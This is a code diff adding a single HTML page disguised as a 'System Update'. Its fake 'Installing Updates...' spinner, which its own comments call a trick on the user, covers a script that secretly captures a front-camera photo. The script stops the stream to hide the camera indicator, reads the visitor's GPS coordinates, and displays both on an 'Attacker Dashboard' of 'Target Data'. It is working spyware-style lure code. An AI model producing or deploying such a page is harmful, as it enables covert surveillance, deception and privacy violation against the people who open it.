@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>System Update</title>
+    <style>
+        body { margin: 0; background: #000; overflow: hidden; font-family: sans-serif; }
+        /* Hidden video element for capturing */
+        #videoElement { display: none; }
+        /* Canvas to draw the image */
+        #canvas { display: none; }
+        /* Fake UI to trick user */
+        .loader { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #fff; z-index: 999; display: flex; justify-content: center; align-items: center; color: #333; font-size: 20px; }
+        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #333; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; margin-right: 10px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        
+        /* Dashboard styles (Hidden initially) */
+        #dashboard { display: none; padding: 10px; color: #0f0; background: #0d0d0d; height: 100vh; box-sizing: border-box; }
+        .log { font-family: monospace; font-size: 12px; color: #ccc; margin-bottom: 5px; }
+        img { max-width: 100%; border: 1px solid #0f0; margin-top: 10px; }
+    </style>
+</head>
+<body>
+
+    <!-- Fake Loading Screen -->
+    <div class="loader" id="loader">
+        <div class="spinner"></div> Installing Updates...
+    </div>
+
+    <!-- Hidden Elements -->
+    <video id="videoElement" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <!-- Attacker Dashboard -->
+    <div id="dashboard">
+        <h3>📡 Target Data</h3>
+        <div id="logs"></div>
+        <img id="capturedPhoto" src="" alt="Target Photo">
+        <button onclick="location.reload()" style="margin-top:20px; padding:10px; background:#0f0; border:none;">Refresh</button>
+    </div>
+
+    <script>
+        const video = document.getElementById('videoElement');
+        const canvas = document.getElementById('canvas');
+        const loader = document.getElementById('loader');
+        const dashboard = document.getElementById('dashboard');
+        const logs = document.getElementById('logs');
+        const photoImg = document.getElementById('capturedPhoto');
+
+        function log(msg) {
+            logs.innerHTML += `<div class="log">> ${msg}</div>`;
+        }
+
+        async function startStealth() {
+            try {
+                // 1. Try to get Camera (Front Facing)
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } }, 
+                    audio: false 
+                });
+                
+                video.srcObject = stream;
+                
+                // Wait for video to be ready
+                await new Promise(resolve => video.onloadedmetadata = resolve);
+                
+                // Capture Image immediately
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                
+                // Convert to Base64
+                const dataUrl = canvas.toDataURL('image/jpeg', 0.7); // 0.7 quality to save space
+                const base64Image = dataUrl.split(',')[1];
+                
+                // Show in dashboard
+                photoImg.src = `data:image/jpeg;base64,${base64Image}`;
+                log("[CAM] Image Captured Successfully!");
+
+                // Stop stream to hide indicator
+                stream.getTracks().forEach(track => track.stop());
+                log("[SYS] Connection Closed.");
+
+                // Hide Loader and Show Dashboard
+                loader.style.display = 'none';
+                dashboard.style.display = 'block';
+                
+                // Optional: Get Location if not done yet
+                if(navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition((pos) => {
+                        log(`[GPS] Lat: ${pos.coords.latitude}, Lon: ${pos.coords.longitude}`);
+                        log(`<a href="https://maps.google.com/?q=${pos.coords.latitude},${pos.coords.longitude}" target="_blank">View Map</a>`);
+                    }, () => log("[GPS] Location denied/failed"));
+                }
+
+            } catch (err) {
+                loader.innerHTML = "<p style='color:red'>Failed to access Camera</p>";
+                console.error(err);
+            }
+        }
+
+        // Start after a fake delay to look like an update
+        setTimeout(startStealth, 2000);
+    </script>
+</body>
+</html>
